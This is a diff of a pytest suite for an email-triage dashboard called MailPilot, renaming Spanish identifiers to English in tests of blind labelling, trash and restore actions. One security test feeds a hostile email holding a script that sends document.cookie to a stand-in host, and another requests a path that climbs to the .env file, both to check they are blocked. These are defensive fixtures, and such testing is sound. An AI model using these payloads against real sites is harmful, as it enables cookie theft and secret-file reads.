@@ -25,7 +25,7 @@ from mailpilot.models import (
     ProposalStatus,
 )
 from mailpilot.emails import save_classification, upsert_emails
-from mailpilot.proposals import decidir_propuesta, generar_propuestas
+from mailpilot.proposals import decide_proposal, generate_proposals
 from tests.test_emails import make_email
 
 pytestmark = pytest.mark.db
@@ -39,9 +39,9 @@ def client(session):
     app.dependency_overrides.clear()
 
 
-def propuesta_lista(session, categoria=Category.PROMOCIONES, razon="porque sí", **campos):
+def ready_proposal(session, category=Category.PROMOCIONES, reason="porque sí", **fields):
     """Deja una propuesta pendiente y la devuelve."""
-    email_data = make_email(campos.pop("message_id", "a"), **campos)
+    email_data = make_email(fields.pop("message_id", "a"), **fields)
     upsert_emails(session, [email_data])
     email = session.execute(
         select(Email).where(Email.gmail_message_id == email_data.gmail_message_id)
@@ -50,12 +50,12 @@ def propuesta_lista(session, categoria=Category.PROMOCIONES, razon="porque sí",
     save_classification(
         session,
         email_id=email.id,
-        category=categoria,
+        category=category,
         confidence=0.9,
-        reasoning=razon,
+        reasoning=reason,
         model_used="qwen3:8b",
     )
-    generar_propuestas(session)
+    generate_proposals(session)
 
     return session.execute(
         select(ActionProposal).where(ActionProposal.email_id == email.id)
@@ -68,15 +68,15 @@ def propuesta_lista(session, categoria=Category.PROMOCIONES, razon="porque sí",
 
 
 def test_pinta_las_propuestas_pendientes(client, session):
-    propuesta_lista(
+    ready_proposal(
         session,
-        categoria=Category.EMPLEO,
-        razon="es una oferta de empleo",
+        category=Category.EMPLEO,
+        reason="es una oferta de empleo",
         subject="Entrevista el jueves",
         sender="rrhh@empresa.com",
     )
 
-    html = client.get("/?ciego=0").text
+    html = client.get("/?blind=0").text
 
     assert "Entrevista el jueves" in html
     assert "rrhh@empresa.com" in html
@@ -89,20 +89,20 @@ def test_marca_la_categoria_que_propuso_el_modelo(client, session):
     pulsar otro es corregir. Si se perdiera esa marca, la usuaria no sabría
     qué le está proponiendo el modelo.
     """
-    propuesta_lista(session, categoria=Category.EMPLEO)
+    ready_proposal(session, category=Category.EMPLEO)
 
-    html = client.get("/?ciego=0").text
+    html = client.get("/?blind=0").text
 
     assert 'class="chip propuesta-actual"' in html
     assert 'data-categoria="empleo"' in html
     # Están las diez opciones, no solo la propuesta: corregir es un clic.
-    for categoria in Category:
-        assert f'data-categoria="{categoria.value}"' in html
+    for category in Category:
+        assert f'data-categoria="{category.value}"' in html
 
 
 def test_las_decididas_desaparecen_de_la_pantalla(client, session):
-    propuesta = propuesta_lista(session, subject="Ya la decidí")
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
+    proposal = ready_proposal(session, subject="Ya la decidí")
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
 
     html = client.get("/").text
 
@@ -111,10 +111,10 @@ def test_las_decididas_desaparecen_de_la_pantalla(client, session):
 
 
 def test_estado_vacio(client):
-    respuesta = client.get("/")
+    response = client.get("/")
 
-    assert respuesta.status_code == 200
-    assert "No hay nada pendiente" in respuesta.text
+    assert response.status_code == 200
+    assert "No hay nada pendiente" in response.text
 
 
 def test_muestra_el_acierto_real(client, session):
@@ -124,13 +124,13 @@ def test_muestra_el_acierto_real(client, session):
     Este número sale del uso real, no del conjunto de evaluación de la Fase 6:
     cada corrección es una etiqueta correcta conseguida sin etiquetar a mano.
     """
-    primera = propuesta_lista(session, Category.PROMOCIONES, message_id="a")
-    segunda = propuesta_lista(session, Category.PROMOCIONES, message_id="b")
+    first = ready_proposal(session, Category.PROMOCIONES, message_id="a")
+    second = ready_proposal(session, Category.PROMOCIONES, message_id="b")
 
-    decidir_propuesta(session, primera.id, ProposalStatus.APPROVED)
-    decidir_propuesta(session, segunda.id, ProposalStatus.MODIFIED, Category.EMPLEO)
+    decide_proposal(session, first.id, ProposalStatus.APPROVED)
+    decide_proposal(session, second.id, ProposalStatus.MODIFIED, Category.EMPLEO)
 
-    html = client.get("/?ciego=0").text
+    html = client.get("/?blind=0").text
 
     assert "50 %" in html
     assert "acierto real" in html
@@ -150,9 +150,9 @@ def test_el_modo_ciego_oculta_lo_que_dijo_el_modelo(client, session):
     la razón, y con etiquetas así el acierto medido sale inflado. Es el mismo
     error que costó 18,7 puntos en la Fase 6, por otro camino.
     """
-    propuesta_lista(session, categoria=Category.EMPLEO, razon="es una oferta de empleo")
+    ready_proposal(session, category=Category.EMPLEO, reason="es una oferta de empleo")
 
-    html = client.get("/?ciego=1").text
+    html = client.get("/?blind=1").text
 
     assert "es una oferta de empleo" not in html
     # Con espacio: así se busca el atributo renderizado `class="chip
@@ -161,8 +161,8 @@ def test_el_modo_ciego_oculta_lo_que_dijo_el_modelo(client, session):
     assert "chip propuesta-actual" not in html
     # `✓ <categoría>`, no el ✓ suelto: ese carácter también aparece dentro del
     # JavaScript de la vista de revisadas, y ahí no delata nada.
-    for categoria in Category:
-        assert f"✓ {categoria.value}" not in html
+    for category in Category:
+        assert f"✓ {category.value}" not in html
     assert "acierto real" not in html
 
 
@@ -171,12 +171,12 @@ def test_el_modo_ciego_sigue_dejando_decidir(client, session):
     Se oculta la pista visual, no la funcionalidad: los diez botones siguen
     ahí y el navegador sigue sabiendo si tu clic es aprobar o corregir.
     """
-    propuesta_lista(session, categoria=Category.EMPLEO)
+    ready_proposal(session, category=Category.EMPLEO)
 
-    html = client.get("/?ciego=1").text
+    html = client.get("/?blind=1").text
 
-    for categoria in Category:
-        assert f'data-categoria="{categoria.value}"' in html
+    for category in Category:
+        assert f'data-categoria="{category.value}"' in html
     assert 'data-propuesta="1"' in html
     assert "Modo ciego" in html
 
@@ -184,7 +184,7 @@ def test_el_modo_ciego_sigue_dejando_decidir(client, session):
 def test_el_modo_normal_sigue_enseñandolo_todo(client, session):
     """
     Ver la propuesta del modelo sigue siendo posible, pero hay que PEDIRLO
-    (`?ciego=0`). El defecto es el ciego.
+    (`?blind=0`). El defecto es el ciego.
 
     Estuvo al revés y no funcionó: bastaba teclear la URL sin el parámetro, o
     pulsar una pestaña —los enlaces no lo arrastran—, para etiquetar anclada
@@ -194,9 +194,9 @@ def test_el_modo_normal_sigue_enseñandolo_todo(client, session):
     olvidarse del ciego solo te quita ayuda; olvidarse del parámetro
     contaminaba los datos en silencio.
     """
-    propuesta_lista(session, categoria=Category.EMPLEO, razon="es una oferta de empleo")
+    ready_proposal(session, category=Category.EMPLEO, reason="es una oferta de empleo")
 
-    html = client.get("/?ciego=0").text
+    html = client.get("/?blind=0").text
 
     assert "es una oferta de empleo" in html
     assert "propuesta-actual" in html
@@ -217,9 +217,9 @@ def test_no_se_puede_salir_de_la_carpeta_de_assets(client):
     subir cuatro niveles hasta el .env no devuelve 200. El test está para que
     siga siendo verdad si algún día se cambia cómo se sirven las imágenes.
     """
-    respuesta = client.get("/static/../../../../.env")
+    response = client.get("/static/../../../../.env")
 
-    assert respuesta.status_code != 200
+    assert response.status_code != 200
 
 
 # ---------------------------------------------------------------------------
@@ -242,11 +242,11 @@ def test_un_correo_hostil_no_inyecta_html(client, session):
     Lo garantiza el autoescapado de Jinja2. Si alguien añade `|safe` a estos
     campos en la plantilla, este test se pone rojo.
     """
-    propuesta_lista(
+    ready_proposal(
         session,
         subject="<script>alert('robado')</script>",
         sender="<img src=x onerror=alert(1)>@malo.com",
-        razon="<script>fetch('http://malo/'+document.cookie)</script>",
+        reason="<script>fetch('http://malo/'+document.cookie)</script>",
     )
 
     html = client.get("/").text
@@ -272,7 +272,7 @@ def test_el_dashboard_no_escribe_nada():
     Las decisiones las manda el navegador a los endpoints JSON de api.py, que
     son el único camino de escritura del sistema. Si algún día alguien añade
     aquí un POST que escriba directamente, se saltaría las reglas de
-    `decidir_propuesta` (una decisión por propuesta, no sobrescribir lo que
+    `decide_proposal` (una decisión por propuesta, no sobrescribir lo que
     dijo el modelo, registro de auditoría).
     """
     from mailpilot import web
@@ -294,8 +294,8 @@ def test_clasificados_marca_TU_eleccion_no_la_del_modelo(client, session):
     es lo que elegiste tú. Si aquí se resaltara la del modelo, verías marcada
     una categoría que precisamente habías descartado.
     """
-    propuesta = propuesta_lista(session, categoria=Category.PROMOCIONES)
-    decidir_propuesta(session, propuesta.id, ProposalStatus.MODIFIED, Category.EMPLEO)
+    proposal = ready_proposal(session, category=Category.PROMOCIONES)
+    decide_proposal(session, proposal.id, ProposalStatus.MODIFIED, Category.EMPLEO)
 
     html = client.get("/clasificados").text
 
@@ -306,46 +306,46 @@ def test_clasificados_marca_TU_eleccion_no_la_del_modelo(client, session):
 
 def test_los_clasificados_se_pueden_rectificar(client, session):
     """Todo clic en esta vista va a /rectify, que no devuelve 409."""
-    propuesta = propuesta_lista(session)
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
+    proposal = ready_proposal(session)
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
 
     html = client.get("/clasificados").text
     assert 'data-rectificar="1"' in html
 
-    respuesta = client.post(
-        f"/proposals/{propuesta.id}/rectify", json={"category": "avisos"}
+    response = client.post(
+        f"/proposals/{proposal.id}/rectify", json={"category": "avisos"}
     )
 
-    assert respuesta.status_code == 200
-    assert respuesta.json()["final_category"] == "avisos"
-    assert respuesta.json()["category"] == "promociones"   # lo del modelo, intacto
+    assert response.status_code == 200
+    assert response.json()["final_category"] == "avisos"
+    assert response.json()["category"] == "promociones"   # lo del modelo, intacto
 
 
 def test_las_pendientes_no_salen_en_clasificados_ni_al_reves(client, session):
-    pendiente = propuesta_lista(session, message_id="a", subject="Sin decidir")
-    decidida = propuesta_lista(session, message_id="b", subject="Ya decidida")
-    decidir_propuesta(session, decidida.id, ProposalStatus.APPROVED)
+    pending_one = ready_proposal(session, message_id="a", subject="Sin decidir")
+    decided = ready_proposal(session, message_id="b", subject="Ya decidida")
+    decide_proposal(session, decided.id, ProposalStatus.APPROVED)
 
-    revisadas = client.get("/clasificados").text
-    assert "Ya decidida" in revisadas
-    assert "Sin decidir" not in revisadas
+    reviewed = client.get("/clasificados").text
+    assert "Ya decidida" in reviewed
+    assert "Sin decidir" not in reviewed
 
-    pendientes = client.get("/").text
-    assert "Sin decidir" in pendientes
-    assert "Ya decidida" not in pendientes
+    pending = client.get("/").text
+    assert "Sin decidir" in pending
+    assert "Ya decidida" not in pending
 
 
 def test_rectificar_algo_pendiente_da_409(client, session):
     """
     El 409 de la Fase 7 sigue en pie: rectificar no es un atajo para saltárselo.
     """
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
 
-    respuesta = client.post(
-        f"/proposals/{propuesta.id}/rectify", json={"category": "avisos"}
+    response = client.post(
+        f"/proposals/{proposal.id}/rectify", json={"category": "avisos"}
     )
 
-    assert respuesta.status_code == 409
+    assert response.status_code == 409
 
 
 def test_los_clasificados_tienen_paginacion(client, session):
@@ -354,8 +354,8 @@ def test_los_clasificados_tienen_paginacion(client, session):
     necesita paginar de verdad, a diferencia de la de pendientes.
     """
     for n in range(3):
-        p = propuesta_lista(session, message_id=f"m{n}", subject=f"Correo {n}")
-        decidir_propuesta(session, p.id, ProposalStatus.APPROVED)
+        p = ready_proposal(session, message_id=f"m{n}", subject=f"Correo {n}")
+        decide_proposal(session, p.id, ProposalStatus.APPROVED)
 
     html = client.get("/clasificados?limit=2").text
 
@@ -376,7 +376,7 @@ def test_la_papelera_es_un_gesto_aparte_de_los_chips(client, session):
     tendrías que decidir entre decir qué es y decir que no lo quieres. Va en su
     propia fila, separada por una línea.
     """
-    propuesta_lista(session)
+    ready_proposal(session)
 
     html = client.get("/").text
 
@@ -384,8 +384,8 @@ def test_la_papelera_es_un_gesto_aparte_de_los_chips(client, session):
     assert "papelera-fila" in html
     # No se ha colado como una categoría más.
     assert 'data-categoria="papelera"' not in html
-    for categoria in Category:
-        assert f'data-categoria="{categoria.value}"' in html
+    for category in Category:
+        assert f'data-categoria="{category.value}"' in html
 
 
 def test_en_modo_ciego_si_hay_papelera(client, session):
@@ -404,8 +404,8 @@ def test_en_modo_ciego_si_hay_papelera(client, session):
     Y no había motivo técnico: lo único que el modo ciego debe ocultar es la
     respuesta del modelo. El botón de papelera no la delata.
     """
-    propuesta_lista(session)
-    html = client.get("/?ciego=1").text
+    ready_proposal(session)
+    html = client.get("/?blind=1").text
 
     assert 'data-papelera="1"' in html
     # Y lo que sí se sigue ocultando, que es de lo que va el modo ciego.
@@ -422,27 +422,27 @@ def test_pedir_papelera_no_toca_gmail_todavia(client, session):
     Pedir solo escribe una fila `pending`. Entre decidir y que Gmail cambie hay
     un paso más, deliberado, para poder ver qué está a punto de pasar.
     """
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
 
-    respuesta = client.post(f"/emails/{propuesta.email_id}/trash")
+    response = client.post(f"/emails/{proposal.email_id}/trash")
 
-    assert respuesta.status_code == 200
-    accion = session.execute(
+    assert response.status_code == 200
+    action = session.execute(
         select(GmailAction).where(GmailAction.action == GmailActionType.MOVE_TO_TRASH)
     ).scalar_one()
-    assert accion.status is GmailActionStatus.PENDING
-    assert accion.executed_at is None
+    assert action.status is GmailActionStatus.PENDING
+    assert action.executed_at is None
 
 
 def test_pedir_papelera_dos_veces_no_encola_dos(client, session):
     """Dos clics seguidos no son un error de la usuaria."""
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
 
-    client.post(f"/emails/{propuesta.email_id}/trash")
-    segunda = client.post(f"/emails/{propuesta.email_id}/trash")
+    client.post(f"/emails/{proposal.email_id}/trash")
+    second = client.post(f"/emails/{proposal.email_id}/trash")
 
-    assert segunda.status_code == 200
-    assert segunda.json()["pedida"] is False
+    assert second.status_code == 200
+    assert second.json()["requested"] is False
     assert len(session.execute(select(GmailAction)).scalars().all()) == 1
 
 
@@ -455,26 +455,26 @@ def test_aprobar_una_categoria_encola_su_etiqueta(client, session):
     Aceptar una categoría es pedir que se etiquete: `categorize` era justo la
     acción propuesta. Rechazar no encola nada.
     """
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
 
-    client.post(f"/proposals/{propuesta.id}/approve")
+    client.post(f"/proposals/{proposal.id}/approve")
 
-    accion = session.execute(select(GmailAction)).scalar_one()
-    assert accion.action is GmailActionType.APPLY_LABEL
-    assert accion.status is GmailActionStatus.PENDING
+    action = session.execute(select(GmailAction)).scalar_one()
+    assert action.action is GmailActionType.APPLY_LABEL
+    assert action.status is GmailActionStatus.PENDING
 
 
 def test_rechazar_no_encola_ninguna_etiqueta(client, session):
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
 
-    client.post(f"/proposals/{propuesta.id}/reject")
+    client.post(f"/proposals/{proposal.id}/reject")
 
     assert session.execute(select(GmailAction)).scalars().all() == []
 
 
 def test_la_barra_avisa_de_que_gmail_no_ha_cambiado(client, session):
-    propuesta = propuesta_lista(session)
-    client.post(f"/proposals/{propuesta.id}/approve")
+    proposal = ready_proposal(session)
+    client.post(f"/proposals/{proposal.id}/approve")
 
     html = client.get("/").text
 
@@ -498,8 +498,8 @@ def test_la_papelera_enseña_lo_tirado_desde_gmail(client, session):
     hizo MailPilot. Un correo que la usuaria arrastró a la papelera desde Gmail
     no tiene ninguna acción detrás, y aun así tiene que salir.
     """
-    propuesta = propuesta_lista(session, subject="Tirado desde Gmail")
-    en_papelera(session, propuesta.email_id)
+    proposal = ready_proposal(session, subject="Tirado desde Gmail")
+    en_papelera(session, proposal.email_id)
 
     html = client.get("/papelera").text
 
@@ -514,10 +514,10 @@ def test_lo_tirado_desaparece_de_pendientes(client, session):
     Preguntar por un correo que ya tiraste es hacerte perder el tiempo con una
     decisión que ya tomaste, aunque la tomaras desde Gmail y no desde aquí.
     """
-    propuesta = propuesta_lista(session, subject="Ya lo tiré")
+    proposal = ready_proposal(session, subject="Ya lo tiré")
     assert "Ya lo tiré" in client.get("/").text
 
-    en_papelera(session, propuesta.email_id)
+    en_papelera(session, proposal.email_id)
 
     assert "Ya lo tiré" not in client.get("/").text
 
@@ -536,19 +536,19 @@ def test_pedir_la_papelera_ya_lo_saca_de_pendientes(client, session):
     por algo que ya pediste tirar es igual de inútil que preguntar por lo que
     ya está tirado.
     """
-    propuesta = propuesta_lista(session, subject="Lo tiro sin mirarlo")
+    proposal = ready_proposal(session, subject="Lo tiro sin mirarlo")
     assert "Lo tiro sin mirarlo" in client.get("/").text
 
     # El mismo camino que usa el botón del dashboard.
-    assert client.post(f"/emails/{propuesta.email_id}/trash").status_code == 200
+    assert client.post(f"/emails/{proposal.email_id}/trash").status_code == 200
 
     assert "Lo tiro sin mirarlo" not in client.get("/").text
 
     # Pero NO se ha inventado una categoría: tirar no responde "qué es esto",
     # y contar la propuesta del modelo como acierto inflaría la medición.
-    session.refresh(propuesta)
-    assert propuesta.status is ProposalStatus.PENDING
-    assert propuesta.final_category is None
+    session.refresh(proposal)
+    assert proposal.status is ProposalStatus.PENDING
+    assert proposal.final_category is None
 
 
 def test_categorizar_y_tirar_se_pueden_hacer_en_cualquier_orden(client, session):
@@ -563,8 +563,8 @@ def test_categorizar_y_tirar_se_pueden_hacer_en_cualquier_orden(client, session)
     Aquí se comprueba por los dos lados: que el servidor acepta las dos
     secuencias, y que la tarjeta trae los dos gestos a la vez.
     """
-    a = propuesta_lista(session, message_id="a", subject="Primero categorizo")
-    b = propuesta_lista(session, message_id="b", subject="Primero tiro")
+    a = ready_proposal(session, message_id="a", subject="Primero categorizo")
+    b = ready_proposal(session, message_id="b", subject="Primero tiro")
 
     html = client.get("/").text
     assert 'data-papelera="1"' in html          # el gesto de tirar
@@ -599,8 +599,8 @@ def test_la_pantalla_de_pendientes_no_borra_tarjetas(client, session):
     Avanzar de pantalla es un botón, no una recarga automática: recargar sola
     quitaba de delante tarjetas que aún se podían corregir.
     """
-    propuesta_lista(session, message_id="a", subject="Sigo aquí")
-    propuesta_lista(session, message_id="b", subject="Y yo también")
+    ready_proposal(session, message_id="a", subject="Sigo aquí")
+    ready_proposal(session, message_id="b", subject="Y yo también")
 
     # Con más pendientes que las mostradas: es cuando hay adónde avanzar.
     html = client.get("/?limit=1").text
@@ -608,9 +608,9 @@ def test_la_pantalla_de_pendientes_no_borra_tarjetas(client, session):
     js = client.get("/static/dashboard.js").text
 
     assert 'id="siguientes"' in html
-    assert "tarjeta.remove()" not in js
+    assert "card.remove()" not in js
     assert "location.reload(), 600" not in js
-    assert 'tarjeta.dataset.decidida = "1"' in js
+    assert 'card.dataset.decidida = "1"' in js
 
 
 def test_el_javascript_no_mete_html_de_los_correos(client):
@@ -621,27 +621,27 @@ def test_el_javascript_no_mete_html_de_los_correos(client):
     """
     js = client.get("/static/dashboard.js").text
 
-    assert "caja.textContent = cuerpo.texto" in js
+    assert "box.textContent = body.text" in js
     assert ".innerHTML" not in js
 
 
 def test_el_titular_no_cuenta_lo_que_has_pedido_tirar(client, session):
     """El número de arriba y la lista tienen que decir lo mismo."""
-    tirado = propuesta_lista(session, message_id="a")
-    propuesta_lista(session, message_id="b")
+    trashed = ready_proposal(session, message_id="a")
+    ready_proposal(session, message_id="b")
     assert "Quedan 2 correos" in client.get("/").text
 
-    client.post(f"/emails/{tirado.email_id}/trash")
+    client.post(f"/emails/{trashed.email_id}/trash")
 
     assert "Queda 1 correo<" in client.get("/").text
 
 
 def test_un_correo_que_ya_no_esta_en_gmail_avisa_hasta_descartarlo(client, session):
     """Un 404 no se arregla reintentando: el aviso dice qué hacer y luego se va."""
-    propuesta = propuesta_lista(session)
+    proposal = ready_proposal(session)
     session.add(
         GmailAction(
-            email_id=propuesta.email_id,
+            email_id=proposal.email_id,
             action=GmailActionType.MOVE_TO_TRASH,
             status=GmailActionStatus.FAILED,
             detail={"error": "HttpError: <HttpError 404 when requesting ...>"},
@@ -651,17 +651,17 @@ def test_un_correo_que_ya_no_esta_en_gmail_avisa_hasta_descartarlo(client, sessi
 
     assert "1 correo ya no está" in client.get("/").text
 
-    client.post(f"/proposals/{propuesta.id}/reject")
+    client.post(f"/proposals/{proposal.id}/reject")
 
     assert "ya no está" not in client.get("/").text
 
 
 def test_una_etiqueta_sin_propuesta_del_modelo_se_explica(client, session):
     """`category` NULL es "el modelo no opinó", no un hueco en la frase."""
-    propuesta = propuesta_lista(session)
-    propuesta.category = None
+    proposal = ready_proposal(session)
+    proposal.category = None
     session.commit()
-    decidir_propuesta(session, propuesta.id, ProposalStatus.MODIFIED, Category.TRAMITES)
+    decide_proposal(session, proposal.id, ProposalStatus.MODIFIED, Category.TRAMITES)
 
     html = client.get("/clasificados").text
 
@@ -671,9 +671,9 @@ def test_una_etiqueta_sin_propuesta_del_modelo_se_explica(client, session):
 
 def test_lo_tirado_no_sale_en_clasificados(client, session):
     """Cada correo en una sola pestaña: la papelera manda sobre clasificado."""
-    propuesta = propuesta_lista(session, subject="Clasificado y tirado")
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
-    en_papelera(session, propuesta.email_id)
+    proposal = ready_proposal(session, subject="Clasificado y tirado")
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
+    en_papelera(session, proposal.email_id)
 
     assert "Clasificado y tirado" not in client.get("/clasificados").text
     assert "Clasificado y tirado" in client.get("/papelera").text
@@ -684,10 +684,10 @@ def test_la_papelera_conserva_la_clasificacion(client, session):
     ADR 002 otra vez: tirar no borra la etiqueta ni la saca del cálculo del
     acierto. La pestaña lo dice en voz alta para que no parezca perdido.
     """
-    propuesta = propuesta_lista(session, categoria=Category.PROMOCIONES)
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
-    antes = client.get("/").text
-    en_papelera(session, propuesta.email_id)
+    proposal = ready_proposal(session, category=Category.PROMOCIONES)
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
+    before = client.get("/").text
+    en_papelera(session, proposal.email_id)
 
     html = client.get("/papelera").text
 
@@ -696,17 +696,17 @@ def test_la_papelera_conserva_la_clasificacion(client, session):
 
 
 def test_las_tres_pestanas_estan_siempre(client, session):
-    for ruta in ("/", "/clasificados", "/papelera"):
-        html = client.get(ruta).text
+    for path in ("/", "/clasificados", "/papelera"):
+        html = client.get(path).text
         assert 'href="/"' in html
         assert 'href="/clasificados"' in html
         assert 'href="/papelera"' in html
 
 
 def test_la_papelera_ofrece_recuperar(client, session):
-    propuesta = propuesta_lista(session, categoria=Category.PROMOCIONES)
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
-    en_papelera(session, propuesta.email_id)
+    proposal = ready_proposal(session, category=Category.PROMOCIONES)
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
+    en_papelera(session, proposal.email_id)
 
     html = client.get("/papelera").text
 
@@ -717,16 +717,16 @@ def test_la_papelera_ofrece_recuperar(client, session):
 
 
 def test_recuperar_encola_las_dos_acciones(client, session):
-    propuesta = propuesta_lista(session)
-    decidir_propuesta(session, propuesta.id, ProposalStatus.APPROVED)
-    en_papelera(session, propuesta.email_id)
+    proposal = ready_proposal(session)
+    decide_proposal(session, proposal.id, ProposalStatus.APPROVED)
+    en_papelera(session, proposal.email_id)
 
-    respuesta = client.post(f"/emails/{propuesta.email_id}/restore")
+    response = client.post(f"/emails/{proposal.email_id}/restore")
 
-    assert respuesta.status_code == 200
-    assert respuesta.json()["pedida"] is True
-    tipos = {a.action for a in session.execute(select(GmailAction)).scalars()}
-    assert GmailActionType.RESTORE_FROM_TRASH in tipos
+    assert response.status_code == 200
+    assert response.json()["requested"] is True
+    kinds = {a.action for a in session.execute(select(GmailAction)).scalars()}
+    assert GmailActionType.RESTORE_FROM_TRASH in kinds
 
 
 def test_recuperar_un_correo_inexistente(client):
@@ -738,8 +738,8 @@ def test_recuperar_no_lo_saca_de_la_lista_hasta_aplicarlo(client, session):
     Sigue en la papelera hasta pulsar «Aplicar en Gmail». Quitarlo antes diría
     que ya está recuperado cuando en Gmail no ha pasado nada.
     """
-    propuesta = propuesta_lista(session, subject="Lo quiero de vuelta")
-    en_papelera(session, propuesta.email_id)
-    client.post(f"/emails/{propuesta.email_id}/restore")
+    proposal = ready_proposal(session, subject="Lo quiero de vuelta")
+    en_papelera(session, proposal.email_id)
+    client.post(f"/emails/{proposal.email_id}/restore")
 
     assert "Lo quiero de vuelta" in client.get("/papelera").text
